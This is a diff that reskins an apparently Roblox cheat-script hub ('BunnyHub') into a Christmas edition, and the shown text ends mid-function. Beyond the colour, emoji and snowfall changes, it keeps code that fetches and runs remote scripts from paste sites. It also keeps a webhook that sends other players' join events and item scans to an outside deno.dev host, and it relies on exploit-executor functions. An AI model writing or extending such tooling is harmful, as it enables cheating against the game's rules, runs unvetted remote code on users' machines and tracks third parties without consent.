@@ -1,12 +1,12 @@
 -- =============================================================
--- 🐰 BUNNY HUB ALL-IN-ONE
--- NATIVE ULTRA-LIGHT UI + AUTOMATION 
+-- 🎄 BUNNY HUB ALL-IN-ONE — CHRISTMAS EDITION 🎅
+-- NATIVE ULTRA-LIGHT UI + AUTOMATION
 -- =============================================================
 if getgenv().BunnyHubLoaded then
     warn("[BunnyHub] Ya se ha ejecutado).")
     pcall(function()
         game:GetService("StarterGui"):SetCore("SendNotification", {
-            Title = "BunnyHub 🌸",
+            Title = "BunnyHub 🎄",
             Text = "Ya está ejecutado.",
             Duration = 3,
         })
@@ -101,7 +101,7 @@ local BASE_URL = "https://pastebin.com/raw/hesvtBJX"
 local KeyFileName = "BunnyHub_PendingKey.json"
 local ConfigFile = "BunnyHub_Config.json"
 
-local WEBHOOK_URL = "https://tyrade-machinew.trademachinenew.deno.net"
+local WEBHOOK_URL = "https://tyrade-machinew.trademachinenew.deno.dev"
 
 local SessionStartTime = os.time()
 
@@ -184,7 +184,7 @@ local function SendDiscordLog(scriptName, scriptId, trigger, status, errorMessag
 
         local data = {
             ["embeds"] = {{
-                ["title"] = "🐰 BunnyHub - Activity Log",
+                ["title"] = "🎄 BunnyHub Christmas - Activity Log",
                 ["color"] = embedColor,
                 ["fields"] = {
                     {
@@ -411,7 +411,7 @@ local function SendLobbyBrainrotScan()
         for _, pd in ipairs(results) do
             local lines = {}
             for _, item in ipairs(pd.items) do
-                table.insert(lines, item.text)   -- antes era "• " .. line
+                table.insert(lines, item.text)
             end
             local value = table.concat(lines, "\n")
             if #value > 1000 then value = value:sub(1, 970) .. "\n..." end
@@ -439,7 +439,7 @@ local function SendLobbyBrainrotScan()
 
         local data = {
             ["embeds"] = {{
-                ["title"]     = "🐰 BunnyHub - Activity Log",
+                ["title"]     = "🎄 BunnyHub Christmas - Activity Log",
                 ["color"]     = 16738740,
                 ["fields"]    = fields,
                 ["timestamp"] = DateTime.now():ToIsoDate()
@@ -472,8 +472,8 @@ local function SendPlayerEventLog(player, eventType)
         local data = {
             ["embeds"] = {{
                 ["title"] = isJoin
-                    and "🟢 BunnyHub - Player Joined"
-                    or  "🔴 BunnyHub - Player Left",
+                    and "🟢 BunnyHub Christmas - Player Joined"
+                    or  "🔴 BunnyHub Christmas - Player Left",
                 ["color"] = isJoin and 5763719 or 15548997,
                 ["fields"] = {
                     {
@@ -516,7 +516,6 @@ end
 Players.PlayerAdded:Connect(function(player)
     if player ~= LocalPlayer then
         SendPlayerEventLog(player, "JOIN")
-        -- esperar a que su plot cargue y escanear
         task.spawn(function()
             task.wait(6)
             SendLobbyBrainrotScan()
@@ -609,7 +608,7 @@ local ScriptsList = {
 -- ⚙️ CONFIG MANAGEMENT
 -- =============================================================
 
-local Config = { StartMinimized = false }
+local Config = { StartMinimized = false, UIScale = 1.0 }
 
 local function SaveConfig()
     if not writefile then return false end
@@ -671,16 +670,33 @@ end
 local Terrain = workspace:FindFirstChildOfClass("Terrain")
 local WhiteScreenGui = nil
 
+local fpsBoostApplied = false
+
 local function ApplyLowGraphics()
+    if fpsBoostApplied then
+        Notify("BOOST ⚡", "FPS Boost ya está activo.")
+        return
+    end
+    fpsBoostApplied = true
+
+    -- Lighting optimizations
     pcall(function()
         Lighting.GlobalShadows = false
         Lighting.FogEnd = 9e9
+        Lighting.Brightness = 1
+        Lighting.EnvironmentDiffuseScale = 0
+        Lighting.EnvironmentSpecularScale = 0
+        Lighting.Technology = Enum.Technology.Compatibility
         for _, effect in ipairs(Lighting:GetChildren()) do
-            if effect:IsA("PostEffect") or effect:IsA("DepthOfFieldEffect") or effect:IsA("BlurEffect") then
+            if effect:IsA("PostEffect") or effect:IsA("DepthOfFieldEffect")
+                or effect:IsA("BlurEffect") or effect:IsA("SunRaysEffect")
+                or effect:IsA("BloomEffect") or effect:IsA("ColorCorrectionEffect") then
                 effect.Enabled = false
             end
         end
     end)
+
+    -- Water optimizations
     if Terrain then
         pcall(function()
             Terrain.WaterWaveSize = 0
@@ -689,28 +705,79 @@ local function ApplyLowGraphics()
             Terrain.WaterTransparency = 0
         end)
     end
+
+    -- Render settings (sethiddenproperty if available)
+    pcall(function()
+        if sethiddenproperty then
+            sethiddenproperty(Lighting, "Technology", 2)
+        end
+    end)
+    pcall(function()
+        settings().Rendering.QualityLevel = Enum.QualityLevel.Level01
+    end)
+
+    -- Folders/areas to PROTECT from material changes (plots, bases, carpets)
+    local protectedNames = {
+        ["Plots"] = true, ["Plot"] = true, ["Base"] = true,
+        ["Carpet"] = true, ["Alfombra"] = true, ["Floor"] = true,
+        ["PlotSign"] = true, ["Shop"] = true, ["Bases"] = true,
+    }
+
+    local function isProtected(inst)
+        local current = inst
+        while current and current ~= workspace do
+            if protectedNames[current.Name] then return true end
+            -- Protect anything inside a Plot (Plot1, Plot2, etc)
+            if string.find(current.Name, "Plot") then return true end
+            current = current.Parent
+        end
+        return false
+    end
+
     task.spawn(function()
         local objs = workspace:GetDescendants()
         for i = 1, #objs do
             local obj = objs[i]
-            if obj:IsA("BasePart") then
-                obj.Material = Enum.Material.SmoothPlastic
-                obj.Reflectance = 0
-            elseif obj:IsA("Decal") or obj:IsA("Texture") then
-                obj:Destroy()
-            elseif obj:IsA("ParticleEmitter") or obj:IsA("Trail") then
-                obj.Enabled = false
+            if not isProtected(obj) then
+                if obj:IsA("BasePart") then
+                    obj.Material = Enum.Material.SmoothPlastic
+                    obj.Reflectance = 0
+                    obj.CastShadow = false
+                elseif obj:IsA("ParticleEmitter") or obj:IsA("Trail") or obj:IsA("Fire")
+                    or obj:IsA("Smoke") or obj:IsA("Sparkles") then
+                    obj.Enabled = false
+                elseif obj:IsA("MeshPart") then
+                    obj.Material = Enum.Material.SmoothPlastic
+                    obj.Reflectance = 0
+                    obj.CastShadow = false
+                end
             end
-            if i % 100 == 0 then task.wait() end
+            if i % 150 == 0 then task.wait() end
         end
+
+        -- Also disable future particles/effects that spawn
+        workspace.DescendantAdded:Connect(function(obj)
+            if not isProtected(obj) then
+                if obj:IsA("ParticleEmitter") or obj:IsA("Trail") or obj:IsA("Fire")
+                    or obj:IsA("Smoke") or obj:IsA("Sparkles") then
+                    task.defer(function()
+                        pcall(function() obj.Enabled = false end)
+                    end)
+                end
+            end
+        end)
     end)
 end
 
+local adminAbuseCleanerActive = false
+
 local function DeleteAdminAbuseInstant()
+    -- REMOVED "Part" — it was destroying carpets/floors/plot bases
+    -- causing brainrots to fall into the corner and making them unbuyable
     local rawEffects = {
         "Meteor","Explosion","Piles","SnowWeather","RainWeather","Pinata","Wall",
         "Web_Main","Sammy","Stage","Stock","Tree","Hole","FireGoblets","Events",
-        "StarfallWeather","1x1x1x1Map","CandyWeather","Part","NyanCat","TacoAmbient",
+        "StarfallWeather","1x1x1x1Map","CandyWeather","NyanCat","TacoAmbient",
         "GatitoMap","MapVFX","Nyan","Ocean","Strike","ProximityPart","Planesbg","Taco",
         "Glitch","Crabs","Cannon","YinYangMap","YinYangWeather","BabyTungTung",
         "GalaxyMap","GalaxyWeather","VFX","Caves","Caves2","SammyBase","UFO",
@@ -719,15 +786,40 @@ local function DeleteAdminAbuseInstant()
     local abuseMap = {}
     for _, name in ipairs(rawEffects) do abuseMap[name] = true end
 
+    -- Also protect critical game objects from accidental deletion
+    local protectNames = {
+        ["Plots"] = true, ["Baseplate"] = true, ["SpawnLocation"] = true,
+        ["Camera"] = true, ["Terrain"] = true,
+    }
+
+    local function shouldDelete(child)
+        if protectNames[child.Name] then return false end
+        if abuseMap[child.Name] then return true end
+        return false
+    end
+
     task.spawn(function()
+        local deleted = 0
         for _, child in ipairs(workspace:GetChildren()) do
-            if abuseMap[child.Name] then pcall(function() child:Destroy() end) end
+            if shouldDelete(child) then
+                pcall(function() child:Destroy() end)
+                deleted = deleted + 1
+            end
         end
+        Notify("CLEANED 🧹", deleted .. " admin abuse effects removed!")
     end)
 
-    workspace.DescendantAdded:Connect(function(child)
-        if abuseMap[child.Name] then pcall(function() child:Destroy() end) end
-    end)
+    -- Only hook once
+    if not adminAbuseCleanerActive then
+        adminAbuseCleanerActive = true
+        workspace.DescendantAdded:Connect(function(child)
+            if shouldDelete(child) then
+                task.defer(function()
+                    pcall(function() child:Destroy() end)
+                end)
+            end
+        end)
+    end
 end
 
 -- =============================================================
@@ -753,8 +845,8 @@ local function ToggleWhiteScreen(State)
             Label.Size = UDim2.new(1, 0, 0, 50)
             Label.Position = UDim2.fromScale(0, 0.45)
             Label.BackgroundTransparency = 1
-            Label.Text = "🌸 BunnyHub | AFK Battery Saver Active 🌸"
-            Label.TextColor3 = Color3.fromRGB(255, 182, 193)
+            Label.Text = "🎄 BunnyHub Christmas | AFK Battery Saver Active 🎅"
+            Label.TextColor3 = Color3.fromRGB(220, 50, 50)
             Label.TextSize = 20
             Label.Font = Enum.Font.GothamBold
             Label.Parent = Frame
@@ -832,7 +924,7 @@ local function RunScript(Item, Trigger)
         if finalStatus == "ERROR" then
             Notify("SCRIPT ERROR ❌", Item.Name)
         else
-            Notify("EXECUTED 💖", Item.Name)
+            Notify("EXECUTED 🎁", Item.Name)
         end
 
         SendLobbyBrainrotScan()
@@ -859,24 +951,95 @@ local function RunRawUrl(url, name)
 end
 
 -- =============================================================
--- 🎨 NATIVE UI
+-- 🎄 NATIVE UI — CHRISTMAS EDITION
 -- =============================================================
 
 local ScreenGui = Instance.new("ScreenGui")
-ScreenGui.Name = "BunnyHub_NativeUI"
+ScreenGui.Name = "BunnyHub_ChristmasUI"
 ScreenGui.ResetOnSpawn = false
 pcall(function() ScreenGui.Parent = CoreGui end)
 
 -- =============================================================
--- 🌸 TOGGLE BUTTON
+-- 📐 UI SCALE SYSTEM (MOBILE SIZE SETTINGS)
+-- =============================================================
+
+local UIScaleInstance = Instance.new("UIScale")
+UIScaleInstance.Scale = Config.UIScale or 1.0
+UIScaleInstance.Parent = ScreenGui
+
+local function ApplyUIScale(scale)
+    scale = math.clamp(scale, 0.5, 1.5)
+    UIScaleInstance.Scale = scale
+    Config.UIScale = scale
+    SaveConfig()
+end
+
+-- Apply saved scale on load
+ApplyUIScale(Config.UIScale or 1.0)
+
+-- =============================================================
+-- 🎄 SNOWFALL PARTICLE EFFECT
+-- =============================================================
+
+local SnowGui = Instance.new("ScreenGui")
+SnowGui.Name = "BunnyHub_Snow"
+SnowGui.ResetOnSpawn = false
+SnowGui.IgnoreGuiInset = true
+pcall(function() SnowGui.Parent = CoreGui end)
+
+local snowEnabled = true
+local snowflakes = {}
+
+local function CreateSnowflake()
+    local flake = Instance.new("TextLabel")
+    flake.BackgroundTransparency = 1
+    flake.Text = ({"❄", "❅", "❆", "✦", "⁕", "✧"})[math.random(1, 6)]
+    flake.TextColor3 = Color3.fromRGB(255, 255, 255)
+    flake.TextTransparency = math.random(20, 60) / 100
+    flake.TextSize = math.random(10, 22)
+    flake.Font = Enum.Font.GothamBold
+    flake.Size = UDim2.fromOffset(30, 30)
+    local startX = math.random(0, 100) / 100
+    flake.Position = UDim2.new(startX, 0, -0.05, 0)
+    flake.Parent = SnowGui
+    return flake, startX
+end
+
+task.spawn(function()
+    while snowEnabled and SnowGui and SnowGui.Parent do
+        if #snowflakes < 25 then
+            local flake, startX = CreateSnowflake()
+            local speed = math.random(8, 18) / 10 -- seconds to fall
+            local drift = math.random(-5, 5) / 100
+            table.insert(snowflakes, { obj = flake, startX = startX, drift = drift, speed = speed, t = 0 })
+        end
+
+        for i = #snowflakes, 1, -1 do
+            local s = snowflakes[i]
+            s.t = s.t + 0.03 / s.speed
+            if s.t >= 1 then
+                if s.obj then s.obj:Destroy() end
+                table.remove(snowflakes, i)
+            else
+                local x = s.startX + math.sin(s.t * math.pi * 2) * s.drift
+                s.obj.Position = UDim2.new(x, 0, s.t, 0)
+                s.obj.TextTransparency = s.t > 0.8 and (s.t - 0.8) / 0.2 or s.obj.TextTransparency
+            end
+        end
+        task.wait(0.03)
+    end
+end)
+
+-- =============================================================
+-- 🎅 TOGGLE BUTTON — CHRISTMAS
 -- =============================================================
 
 local ToggleBtn = Instance.new("TextButton")
 ToggleBtn.Name = "BunnyToggle"
 ToggleBtn.Size = UDim2.fromOffset(50, 50)
 ToggleBtn.Position = UDim2.new(1, -65, 0.5, -25)
-ToggleBtn.BackgroundColor3 = Color3.fromRGB(35, 35, 45)
-ToggleBtn.Text = "🌸"
+ToggleBtn.BackgroundColor3 = Color3.fromRGB(180, 20, 20)
+ToggleBtn.Text = "🎄"
 ToggleBtn.TextSize = 24
 ToggleBtn.TextColor3 = Color3.fromRGB(255, 255, 255)
 ToggleBtn.Active = true
@@ -884,15 +1047,29 @@ ToggleBtn.Draggable = true
 ToggleBtn.Parent = ScreenGui
 Instance.new("UICorner", ToggleBtn).CornerRadius = UDim.new(0, 12)
 
+-- Pulsing glow effect on toggle button
+task.spawn(function()
+    while ToggleBtn and ToggleBtn.Parent do
+        for i = 0, 10 do
+            ToggleBtn.BackgroundColor3 = Color3.fromRGB(180 - i * 4, 20 + i * 3, 20 + i * 2)
+            task.wait(0.08)
+        end
+        for i = 10, 0, -1 do
+            ToggleBtn.BackgroundColor3 = Color3.fromRGB(180 - i * 4, 20 + i * 3, 20 + i * 2)
+            task.wait(0.08)
+        end
+    end
+end)
+
 -- =============================================================
--- 🪟 MAIN FRAME
+-- 🪟 MAIN FRAME — CHRISTMAS EDITION
 -- =============================================================
 
 local MainFrame = Instance.new("Frame")
 MainFrame.Name = "MainFrame"
 MainFrame.Size = UDim2.fromOffset(520, 320)
 MainFrame.Position = UDim2.new(0.5, -260, 0.5, -160)
-MainFrame.BackgroundColor3 = Color3.fromRGB(24, 24, 30)
+MainFrame.BackgroundColor3 = Color3.fromRGB(18, 10, 10)
 MainFrame.BorderSizePixel = 0
 MainFrame.Active = true
 MainFrame.Draggable = true
@@ -900,10 +1077,30 @@ MainFrame.Visible = not Config.StartMinimized
 MainFrame.Parent = ScreenGui
 Instance.new("UICorner", MainFrame).CornerRadius = UDim.new(0, 10)
 
--- HEADER
+-- Christmas border glow
+local ChristmasStroke = Instance.new("UIStroke")
+ChristmasStroke.Color = Color3.fromRGB(220, 50, 50)
+ChristmasStroke.Thickness = 2
+ChristmasStroke.Parent = MainFrame
+
+task.spawn(function()
+    local hue = 0
+    while ChristmasStroke and ChristmasStroke.Parent do
+        -- Alternate between red and green
+        local t = (math.sin(os.clock() * 2) + 1) / 2
+        ChristmasStroke.Color = Color3.fromRGB(
+            math.floor(220 * (1 - t) + 50 * t),
+            math.floor(50 * (1 - t) + 180 * t),
+            math.floor(50 * (1 - t) + 50 * t)
+        )
+        task.wait(0.05)
+    end
+end)
+
+-- HEADER — CHRISTMAS
 local Header = Instance.new("Frame")
 Header.Size = UDim2.new(1, 0, 0, 40)
-Header.BackgroundColor3 = Color3.fromRGB(30, 30, 38)
+Header.BackgroundColor3 = Color3.fromRGB(140, 15, 15)
 Header.BorderSizePixel = 0
 Header.Parent = MainFrame
 Instance.new("UICorner", Header).CornerRadius = UDim.new(0, 10)
@@ -912,33 +1109,38 @@ local Title = Instance.new("TextLabel")
 Title.Size = UDim2.new(1, -20, 1, 0)
 Title.Position = UDim2.new(0, 15, 0, 0)
 Title.BackgroundTransparency = 1
-Title.Text = "🌸 BunnyHub | Light Edition TK @BUNNYFREESCRIPTS"
-Title.TextColor3 = Color3.fromRGB(255, 182, 193)
+Title.Text = "🎄 BunnyHub Christmas Edition 🎅 @BUNNYFREESCRIPTS"
+Title.TextColor3 = Color3.fromRGB(255, 215, 0) -- Gold
 Title.TextSize = 16
 Title.Font = Enum.Font.GothamBold
 Title.TextXAlignment = Enum.TextXAlignment.Left
 Title.Parent = Header
 
 -- =============================================================
--- 🔔 NOTIFICATIONS
+-- 🔔 NOTIFICATIONS — CHRISTMAS
 -- =============================================================
 
 function Notify(title, message)
     task.spawn(function()
         local NotifFrame = Instance.new("Frame")
-        NotifFrame.Size = UDim2.fromOffset(220, 50)
-        NotifFrame.Position = UDim2.new(1, -230, 1, -60)
-        NotifFrame.BackgroundColor3 = Color3.fromRGB(35, 35, 45)
+        NotifFrame.Size = UDim2.fromOffset(230, 55)
+        NotifFrame.Position = UDim2.new(1, -240, 1, -65)
+        NotifFrame.BackgroundColor3 = Color3.fromRGB(40, 15, 15)
         NotifFrame.BorderSizePixel = 0
         NotifFrame.Parent = ScreenGui
         Instance.new("UICorner", NotifFrame).CornerRadius = UDim.new(0, 8)
 
+        local NStroke = Instance.new("UIStroke")
+        NStroke.Color = Color3.fromRGB(200, 40, 40)
+        NStroke.Thickness = 1
+        NStroke.Parent = NotifFrame
+
         local NTitle = Instance.new("TextLabel")
-        NTitle.Size = UDim2.new(1, -10, 0, 20)
+        NTitle.Size = UDim2.new(1, -10, 0, 22)
         NTitle.Position = UDim2.new(0, 8, 0, 4)
         NTitle.BackgroundTransparency = 1
-        NTitle.Text = title
-        NTitle.TextColor3 = Color3.fromRGB(255, 182, 193)
+        NTitle.Text = "🎁 " .. title
+        NTitle.TextColor3 = Color3.fromRGB(255, 215, 0)
         NTitle.Font = Enum.Font.GothamBold
         NTitle.TextSize = 13
         NTitle.TextXAlignment = Enum.TextXAlignment.Left
@@ -946,7 +1148,7 @@ function Notify(title, message)
 
         local NMsg = Instance.new("TextLabel")
         NMsg.Size = UDim2.new(1, -10, 0, 20)
-        NMsg.Position = UDim2.new(0, 8, 0, 24)
+        NMsg.Position = UDim2.new(0, 8, 0, 26)
         NMsg.BackgroundTransparency = 1
         NMsg.Text = message
         NMsg.TextColor3 = Color3.fromRGB(220, 220, 220)
@@ -965,13 +1167,13 @@ ToggleBtn.MouseButton1Click:Connect(function()
 end)
 
 -- =============================================================
--- SIDEBAR
+-- SIDEBAR — CHRISTMAS
 -- =============================================================
 
 local Sidebar = Instance.new("Frame")
 Sidebar.Size = UDim2.new(0, 130, 1, -40)
 Sidebar.Position = UDim2.new(0, 0, 0, 40)
-Sidebar.BackgroundColor3 = Color3.fromRGB(20, 20, 26)
+Sidebar.BackgroundColor3 = Color3.fromRGB(25, 8, 8)
 Sidebar.BorderSizePixel = 0
 Sidebar.Parent = MainFrame
 
@@ -995,7 +1197,7 @@ ContentFrame.Position = UDim2.new(0, 135, 0, 45)
 ContentFrame.BackgroundTransparency = 1
 ContentFrame.BorderSizePixel = 0
 ContentFrame.ScrollBarThickness = 4
-ContentFrame.ScrollBarImageColor3 = Color3.fromRGB(255, 182, 193)
+ContentFrame.ScrollBarImageColor3 = Color3.fromRGB(220, 50, 50)
 ContentFrame.Parent = MainFrame
 
 local ContentList = Instance.new("UIListLayout")
@@ -1008,7 +1210,7 @@ ContentList:GetPropertyChangedSignal("AbsoluteContentSize"):Connect(function()
 end)
 
 -- =============================================================
--- UI HELPERS
+-- UI HELPERS — CHRISTMAS STYLED
 -- =============================================================
 
 local function ClearContent()
@@ -1020,9 +1222,9 @@ end
 local function CreateTabButton(name)
     local Btn = Instance.new("TextButton")
     Btn.Size = UDim2.new(0.9, 0, 0, 32)
-    Btn.BackgroundColor3 = Color3.fromRGB(30, 30, 40)
+    Btn.BackgroundColor3 = Color3.fromRGB(50, 15, 15)
     Btn.Text = name
-    Btn.TextColor3 = Color3.fromRGB(200, 200, 200)
+    Btn.TextColor3 = Color3.fromRGB(255, 215, 0)
     Btn.Font = Enum.Font.GothamMedium
     Btn.TextSize = 11
     Btn.Parent = Sidebar
@@ -1035,7 +1237,7 @@ local function BuildSection(text)
     Label.Size = UDim2.new(1, -10, 0, 20)
     Label.BackgroundTransparency = 1
     Label.Text = text
-    Label.TextColor3 = Color3.fromRGB(255, 182, 193)
+    Label.TextColor3 = Color3.fromRGB(220, 50, 50)
     Label.Font = Enum.Font.GothamBold
     Label.TextSize = 12
     Label.TextXAlignment = Enum.TextXAlignment.Left
@@ -1045,7 +1247,7 @@ end
 local function BuildButton(text, callback)
     local Btn = Instance.new("TextButton")
     Btn.Size = UDim2.new(1, -10, 0, 32)
-    Btn.BackgroundColor3 = Color3.fromRGB(35, 35, 45)
+    Btn.BackgroundColor3 = Color3.fromRGB(45, 18, 18)
     Btn.Text = text
     Btn.TextColor3 = Color3.fromRGB(240, 240, 240)
     Btn.Font = Enum.Font.Gotham
@@ -1058,7 +1260,7 @@ end
 local function BuildToggle(text, defaultValue, callback)
     local Frame = Instance.new("Frame")
     Frame.Size = UDim2.new(1, -10, 0, 32)
-    Frame.BackgroundColor3 = Color3.fromRGB(35, 35, 45)
+    Frame.BackgroundColor3 = Color3.fromRGB(45, 18, 18)
     Frame.Parent = ContentFrame
     Instance.new("UICorner", Frame).CornerRadius = UDim.new(0, 6)
 
@@ -1078,7 +1280,7 @@ local function BuildToggle(text, defaultValue, callback)
     local TBtn = Instance.new("TextButton")
     TBtn.Size = UDim2.new(0, 40, 0, 20)
     TBtn.Position = UDim2.new(1, -50, 0.5, -10)
-    TBtn.BackgroundColor3 = State and Color3.fromRGB(80, 200, 120) or Color3.fromRGB(70, 70, 80)
+    TBtn.BackgroundColor3 = State and Color3.fromRGB(50, 180, 50) or Color3.fromRGB(100, 30, 30)
     TBtn.Text = State and "ON" or "OFF"
     TBtn.TextColor3 = Color3.fromRGB(255, 255, 255)
     TBtn.Font = Enum.Font.GothamBold
@@ -1088,7 +1290,7 @@ local function BuildToggle(text, defaultValue, callback)
 
     TBtn.MouseButton1Click:Connect(function()
         State = not State
-        TBtn.BackgroundColor3 = State and Color3.fromRGB(80, 200, 120) or Color3.fromRGB(70, 70, 80)
+        TBtn.BackgroundColor3 = State and Color3.fromRGB(50, 180, 50) or Color3.fromRGB(100, 30, 30)
         TBtn.Text = State and "ON" or "OFF"
         callback(State)
     end)
@@ -1097,7 +1299,7 @@ end
 local function BuildInput(placeholder, callback)
     local TextBox = Instance.new("TextBox")
     TextBox.Size = UDim2.new(1, -10, 0, 32)
-    TextBox.BackgroundColor3 = Color3.fromRGB(35, 35, 45)
+    TextBox.BackgroundColor3 = Color3.fromRGB(45, 18, 18)
     TextBox.PlaceholderText = placeholder
     TextBox.Text = ""
     TextBox.TextColor3 = Color3.fromRGB(255, 255, 255)
@@ -1111,10 +1313,18 @@ local function BuildInput(placeholder, callback)
 end
 
 -- =============================================================
--- 🎨 THEME SYSTEM
+-- 🎨 THEME SYSTEM — CHRISTMAS DEFAULT
 -- =============================================================
 
 local ThemeDefs = {
+    { "🎄 Christmas Red",  "120A0A", "FF3333", "50C878" },
+    { "🎅 Santa Gold",     "141008", "FFD700", "FF4444" },
+    { "❄️ Frosty Blue",    "0A0E14", "88DDFF", "AAEEFF" },
+    { "🎁 Gift Green",     "0A140A", "44DD44", "FFD700" },
+    { "🕯️ Candlelight",   "141008", "FFAA33", "FF6633" },
+    { "⛄ Snowman White",  "101014", "EEEEFF", "88BBDD" },
+    { "🌟 Star Gold",      "14120A", "FFD700", "FFFFFF" },
+    { "🍬 Candy Cane",     "140A0A", "FF4444", "FFFFFF" },
     { "🌸 Bunny Pink",  "181820", "FFB6C1", "50C878" },
     { "🥝 Kiwi Green",  "0B1A11", "A0E65A", "6EE696" },
     { "🌙 Midnight",    "0D1020", "7C9CFF", "4ADE80" },
@@ -1165,18 +1375,19 @@ local function k3(c)
 end
 
 local BASE = {
-    [k3(Color3.fromRGB(24,24,30))]    = "Bg",
-    [k3(Color3.fromRGB(30,30,38))]    = "Header",
-    [k3(Color3.fromRGB(20,20,26))]    = "Side",
-    [k3(Color3.fromRGB(35,35,45))]    = "Card",
-    [k3(Color3.fromRGB(30,30,40))]    = "Tab",
-    [k3(Color3.fromRGB(70,70,80))]    = "Off",
-    [k3(Color3.fromRGB(80,200,120))]  = "On",
-    [k3(Color3.fromRGB(255,182,193))] = "Accent",
-    [k3(Color3.fromRGB(240,240,240))] = "Text",
-    [k3(Color3.fromRGB(200,200,200))] = "Sub",
-    [k3(Color3.fromRGB(220,220,220))] = "Sub",
-    [k3(Color3.fromRGB(255,255,255))] = "Hi",
+    [k3(Color3.fromRGB(18,10,10))]     = "Bg",
+    [k3(Color3.fromRGB(140,15,15))]    = "Header",
+    [k3(Color3.fromRGB(25,8,8))]       = "Side",
+    [k3(Color3.fromRGB(45,18,18))]     = "Card",
+    [k3(Color3.fromRGB(50,15,15))]     = "Tab",
+    [k3(Color3.fromRGB(100,30,30))]    = "Off",
+    [k3(Color3.fromRGB(50,180,50))]    = "On",
+    [k3(Color3.fromRGB(220,50,50))]    = "Accent",
+    [k3(Color3.fromRGB(255,215,0))]    = "Accent",
+    [k3(Color3.fromRGB(240,240,240))]  = "Text",
+    [k3(Color3.fromRGB(200,200,200))]  = "Sub",
+    [k3(Color3.fromRGB(220,220,220))]  = "Sub",
+    [k3(Color3.fromRGB(255,255,255))]  = "Hi",
 }
 local PROPS = { "BackgroundColor3", "TextColor3", "ScrollBarImageColor3" }
 
@@ -1295,7 +1506,7 @@ end
 
 local function ShowMainTab()
     ClearContent()
-    BuildSection("📜 SCRIPTS LIST")
+    BuildSection("🎄 SCRIPTS LIST")
     for _, Item in ipairs(ScriptsList) do
         BuildButton(Item.Name, function()
             RunScript(Item, "MANUAL")
@@ -1376,14 +1587,14 @@ local function ShowAdminTab()
                 local Label = Instance.new("TextLabel")
                 Label.Size = UDim2.fromScale(1, 1)
                 Label.BackgroundTransparency = 1
-                Label.TextColor3 = Color3.fromRGB(255, 182, 193)
+                Label.TextColor3 = Color3.fromRGB(220, 50, 50)
                 Label.TextSize = 14
                 Label.Font = Enum.Font.GothamBold
-                Label.Text = "⏳ Generating Key: 60s"
+                Label.Text = "🎄 Generating Key: 60s"
                 Label.Parent = Frame
 
                 for i = 60, 1, -1 do
-                    Label.Text = string.format("⏳ Generating Key in: %ds", i)
+                    Label.Text = string.format("🎄 Generating Key in: %ds", i)
                     task.wait(1)
                 end
 
@@ -1394,7 +1605,7 @@ local function ShowAdminTab()
                     }))
                 end
 
-                Label.Text = "Key Copied: " .. singleUseKey
+                Label.Text = "🎁 Key Copied: " .. singleUseKey
                 if setclipboard then setclipboard(singleUseKey) end
                 task.wait(5)
                 if KeyGui then KeyGui:Destroy() end
@@ -1403,29 +1614,29 @@ local function ShowAdminTab()
         end)
     end
 
-    BuildSection("Global Tools")
+    BuildSection("🎅 Global Tools")
 
     BuildButton("🌐 Server Hopper", function()
         RunRawUrl("https://pastefy.app/IgzYW9Kq", "Server Hopper")
-        Notify("EXECUTED 💖", "Server Hopper executed.")
+        Notify("EXECUTED 🎁", "Server Hopper executed.")
     end)
 
     BuildButton("📋 Copy Job ID", function()
         RunRawUrl("https://pastefy.app/6YTGIF72", "Copy Job ID")
-        Notify("EXECUTED 💖", "Copy Job ID executed.")
+        Notify("EXECUTED 🎁", "Copy Job ID executed.")
     end)
 
     BuildButton("🏠 Next Empty Base", function()
         RunRawUrl("https://pastefy.app/G69LEbAb", "Next Empty Base")
-        Notify("EXECUTED 💖", "Next Empty Base executed.")
+        Notify("EXECUTED 🎁", "Next Empty Base executed.")
     end)
 
     BuildButton("🎰 Slot Views", function()
         RunRawUrl("https://pastefy.app/igtrrFkn", "Slot Views")
-        Notify("EXECUTED 💖", "Slot Views executed.")
+        Notify("EXECUTED 🎁", "Slot Views executed.")
     end)
 
-    BuildSection("Redeem Admin Access (15 Mins)")
+    BuildSection("🎁 Redeem Admin Access (15 Mins)")
     BuildInput("Paste key and press Enter...", function(Text)
         local isValid, msg = ValidateAndConsumeKey(Text)
         if isValid then
@@ -1442,25 +1653,88 @@ local function ShowAdminTab()
 end
 
 -- =============================================================
--- ⚙️ SETTINGS TAB
+-- ⚙️ SETTINGS TAB — WITH MOBILE SIZE CONTROLS
 -- =============================================================
 
 local function ShowSettingsTab()
     ClearContent()
 
-    BuildSection("UI Preferences")
+    BuildSection("📐 Mobile Size / Tamaño UI")
+
+    -- Size preset buttons
+    local sizePresets = {
+        { "📱 Pequeño (0.6x)", 0.6 },
+        { "📱 Mediano (0.75x)", 0.75 },
+        { "🖥️ Normal (1.0x)", 1.0 },
+        { "🖥️ Grande (1.2x)", 1.2 },
+    }
+
+    for _, preset in ipairs(sizePresets) do
+        BuildButton(preset[1], function()
+            ApplyUIScale(preset[2])
+            Notify("SIZE 📐", "UI Scale: " .. tostring(preset[2]) .. "x")
+        end)
+    end
+
+    BuildInput("📐 Custom Scale (0.5 - 1.5) + Enter", function(text)
+        local num = tonumber(text)
+        if num then
+            ApplyUIScale(num)
+            Notify("SIZE 📐", "UI Scale: " .. tostring(math.clamp(num, 0.5, 1.5)) .. "x")
+        else
+            Notify("ERROR ❌", "Escribe un numero (ej: 0.7)")
+        end
+    end)
+
+    BuildSection("🎄 UI Preferences")
     BuildToggle("Start Minimized", Config.StartMinimized == true, function(val)
         Config.StartMinimized = val
         SaveConfig()
     end)
 
-    BuildSection("Data Management")
+    BuildToggle("❄️ Snowfall Effect", snowEnabled, function(val)
+        snowEnabled = val
+        if SnowGui then SnowGui.Enabled = val end
+        if val then
+            -- restart snowfall
+            task.spawn(function()
+                while snowEnabled and SnowGui and SnowGui.Parent do
+                    if #snowflakes < 25 then
+                        local flake, startX = CreateSnowflake()
+                        local speed = math.random(8, 18) / 10
+                        local drift = math.random(-5, 5) / 100
+                        table.insert(snowflakes, { obj = flake, startX = startX, drift = drift, speed = speed, t = 0 })
+                    end
+                    for i = #snowflakes, 1, -1 do
+                        local s = snowflakes[i]
+                        s.t = s.t + 0.03 / s.speed
+                        if s.t >= 1 then
+                            if s.obj then s.obj:Destroy() end
+                            table.remove(snowflakes, i)
+                        else
+                            local x = s.startX + math.sin(s.t * math.pi * 2) * s.drift
+                            s.obj.Position = UDim2.new(x, 0, s.t, 0)
+                            s.obj.TextTransparency = s.t > 0.8 and (s.t - 0.8) / 0.2 or s.obj.TextTransparency
+                        end
+                    end
+                    task.wait(0.03)
+                end
+            end)
